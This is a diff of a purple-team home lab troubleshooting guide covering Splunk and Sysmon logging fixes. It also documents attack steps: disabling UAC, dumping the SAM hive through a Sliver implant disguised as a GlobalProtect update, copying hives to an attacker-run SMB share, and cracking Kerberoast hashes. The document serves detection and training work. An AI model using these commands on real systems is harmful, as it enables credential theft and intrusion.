@@ -1,10 +1,10 @@
-# Purple Team Home Lab — Issues & Solutions
+# Purple Team Home Lab - Issues & Solutions
 
 **Documented problems during setup and testing**
 
 ---
 
-## ISSUE #1 — Sysmon EC3 not arriving in Splunk
+## ISSUE #1 - Sysmon EC3 not arriving in Splunk
 
 **Symptom:** `EventCode=3` queries return empty even though Sysmon is generating events locally.
 
@@ -34,7 +34,7 @@ Restart-Service SplunkForwarder
 
 ---
 
-## ISSUE #2 — Sysmon log ACL — forwarder has no access
+## ISSUE #2 - Sysmon log ACL - forwarder has no access
 
 **Symptom:** Forwarder starts but does not read Sysmon log. No Sysmon errors in splunkd.log.
 
@@ -43,7 +43,7 @@ Restart-Service SplunkForwarder
 **Diagnosis:**
 ```cmd
 wevtutil.exe gl "Microsoft-Windows-Sysmon/Operational"
-# Check channelAccess — must include (A;;0x1;;;NS)
+# Check channelAccess - must include (A;;0x1;;;NS)
 ```
 
 **Fix:**
@@ -55,13 +55,13 @@ wevtutil.exe sl "Microsoft-Windows-Sysmon/Operational" /ca:O:BAG:SYD:(A;;0xf0007
 
 ---
 
-## ISSUE #3 — EC4769 (Kerberoasting) not logging
+## ISSUE #3 - EC4769 (Kerberoasting) not logging
 
 **Symptom:** Kerberoasting executed but Splunk receives no EC4769. Local auditpol shows "No Auditing" even after `auditpol /set`.
 
 **Root cause:** Group Policy overrides local auditpol. On the Domain Controller, `Default Domain Controllers Policy` controls audit settings. Local `auditpol /set` has no effect.
 
-**Fix — on HYDRA-DC:**
+**Fix - on HYDRA-DC:**
 ```
 gpmc.msc → Forest → Domains → MARVEL.local → Domain Controllers →
 Default Domain Controllers Policy → Edit →
@@ -81,13 +81,13 @@ auditpol /get /subcategory:"Kerberos Service Ticket Operations"
 
 ---
 
-## ISSUE #4 — EC4698 (Scheduled Task) not logging
+## ISSUE #4 - EC4698 (Scheduled Task) not logging
 
 **Symptom:** Scheduled task created but no EC4698 in Splunk. `auditpol /get` shows "No Auditing" for "Other Object Access Events" even after local set.
 
 **Root cause:** Same issue as #3, a GPO override. For endpoint machines, `Default Domain Policy` controls audit settings.
 
-**Fix — on HYDRA-DC:**
+**Fix - on HYDRA-DC:**
 ```
 gpmc.msc → Default Domain Policy → Edit →
 Computer Configuration → Policies → Windows Settings → Security Settings →
@@ -111,41 +111,41 @@ auditpol /get /subcategory:"Other Object Access Events"
 
 ---
 
-## ISSUE #5 — reg save Access Denied through Sliver shell
+## ISSUE #5 - reg save Access Denied through Sliver shell
 
 **Symptom:** `reg save HKLM\SAM` returns "Access Denied" even when the user is in the Administrators group.
 
 **Root cause:** UAC (User Account Control) is enabled. Even Administrator users get a split token: a standard token for normal operations, and an elevated token only when explicitly accepting a UAC prompt. Sliver shell inherits the non-elevated token.
 
-**Temporary fix for lab — disable UAC on THEPUNISHER:**
+**Temporary fix for lab - disable UAC on THEPUNISHER:**
 ```cmd
 reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v EnableLUA /t REG_DWORD /d 0 /f
 # Reboot
 ```
 
-**Alternative without UAC disable — run implant elevated:**
+**Alternative without UAC disable - run implant elevated:**
 - Right-click GlobalProtect_Update.exe → Run as Administrator
 - New Sliver session will have an elevated token
 
 **Verify:**
 ```cmd
 whoami /priv | findstr SeBackupPrivilege
-# Must show SeBackupPrivilege (Disabled is ok — reg save will enable it)
+# Must show SeBackupPrivilege (Disabled is ok - reg save will enable it)
 ```
 
 **Lesson learned:** In a real enterprise, UAC bypass is a separate technique (T1548.002). For lab demo, we disable UAC to focus the narrative on credential dumping, not UAC bypass.
 
 ---
 
-## ISSUE #6 — SMB share Access Denied when copying hive files
+## ISSUE #6 - SMB share Access Denied when copying hive files
 
 **Symptom:** `copy C:\Temp\sam.hive \\192.168.182.133\share\sam.hive` returns "Access Denied" or "Network path not found".
 
 **Root cause:** impacket-smbserver without authentication requires Windows to authenticate anonymously. Newer Windows versions block this.
 
-**Fix — run with credentials:**
+**Fix - run with credentials:**
 ```bash
-# Kali — kill old share
+# Kali - kill old share
 sudo kill -9 $(sudo lsof -t -i:445)
 
 # Create directory with permissions
@@ -156,7 +156,7 @@ chmod 777 /tmp/share
 sudo impacket-smbserver share /tmp/share -smb2support -username kali -password kali
 ```
 
-**On THEPUNISHER — authenticate before copying:**
+**On THEPUNISHER - authenticate before copying:**
 ```cmd
 net use \\192.168.182.133\share /user:kali kali
 copy C:\Temp\sam.hive \\192.168.182.133\share\sam.hive
@@ -166,20 +166,20 @@ copy C:\Temp\sam.hive \\192.168.182.133\share\sam.hive
 
 ---
 
-## ISSUE #7 — Hashcat memory error on Kali VM
+## ISSUE #7 - Hashcat memory error on Kali VM
 
 **Symptom:** Hashcat crashes with "Not enough allocatable device memory" on Kali VM with 1GB RAM.
 
 **Root cause:** Kali VM has only 1GB RAM. Hashcat for mode 13100 (Kerberos TGS) requires a minimum of ~512MB allocatable memory for dictionary attack with rockyou.txt.
 
-**Fix option 1 — increase Kali VM RAM to 2GB** (recommended)
+**Fix option 1 - increase Kali VM RAM to 2GB** (recommended)
 
-**Fix option 2 — use John the Ripper:**
+**Fix option 2 - use John the Ripper:**
 ```bash
 john /tmp/kerberoast.hashes --wordlist=/usr/share/wordlists/rockyou.txt
 ```
 
-**Fix option 3 — hashcat with -O flag (optimized kernels):**
+**Fix option 3 - hashcat with -O flag (optimized kernels):**
 ```bash
 hashcat -m 13100 /tmp/kerberoast.hashes /usr/share/wordlists/rockyou.txt --force -O
 ```
@@ -188,7 +188,7 @@ hashcat -m 13100 /tmp/kerberoast.hashes /usr/share/wordlists/rockyou.txt --force
 
 ---
 
-## ISSUE #8 — Sysmon config not applying — schema version mismatch
+## ISSUE #8 - Sysmon config not applying - schema version mismatch
 
 **Symptom:** `sysmon64 -c config.xml` gives an error or does not apply new rules.
 
@@ -204,7 +204,7 @@ sysmon64 -c
 
 ---
 
-## ISSUE #9 — Splunk restart as wrong user
+## ISSUE #9 - Splunk restart as wrong user
 
 **Symptom:** `/opt/splunk/bin/splunk restart` returns "Failed to run splunk as SPLUNK_OS_USER."
 
@@ -219,18 +219,18 @@ sudo -u splunk /opt/splunk/bin/splunk restart
 
 ---
 
-## ISSUE #10 — Timestamp problem after VM pause/resume
+## ISSUE #10 - Timestamp problem after VM pause/resume
 
 **Symptom:** Splunk events have wrong timestamps after VM pause/resume. Events can be an hour or more ahead/behind.
 
 **Root cause:** VM clock desyncs on pause/resume. Windows Time Service (W32tm) does not resync automatically fast enough.
 
-**Fix — on all Windows machines:**
+**Fix - on all Windows machines:**
 ```powershell
 w32tm /resync /force
 ```
 
-**Fix — Splunk props.conf (for Sysmon):**
+**Fix - Splunk props.conf (for Sysmon):**
 ```ini
 [source::WinEventLog:Microsoft-Windows-Sysmon/Operational]
 DATETIME_CONFIG = CURRENT
@@ -258,7 +258,7 @@ anything. This one shipped unmatched for two lab versions.
 
 ---
 
-## ISSUE #11 — BloodHound uses IPv6 for LDAP connection
+## ISSUE #11 - BloodHound uses IPv6 for LDAP connection
 
 **Symptom:** BloodHound-python connects to IPv6 address instead of IPv4, can cause timeouts in some configurations.
 
@@ -279,7 +279,7 @@ bloodhound-python -c All -u fcastle -p Password1 -d MARVEL.LOCAL -ns 192.168.182
 
 ---
 
-## SUMMARY — Critical steps before recording
+## SUMMARY - Critical steps before recording
 
 | Step | Machine | Command |
 |---|---|---|
